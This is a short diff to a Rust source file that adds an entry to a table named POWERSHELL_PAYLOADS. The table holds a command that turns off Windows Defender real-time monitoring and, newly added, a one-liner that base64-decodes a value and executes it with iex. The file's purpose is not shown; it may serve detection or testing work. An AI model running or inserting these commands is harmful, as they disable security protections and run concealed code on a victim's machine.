@@ -22,6 +22,10 @@ const POWERSHELL_PAYLOADS: &[(&str, &str)] = &[
         "disable-defender",
         "Set-MpPreference -DisableRealtimeMonitoring $true",
     ),
+    (
+        "decode-and-run",
+        "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($x)))",
+    ),
 ];
 
 /// A way to write a command so that it still runs.
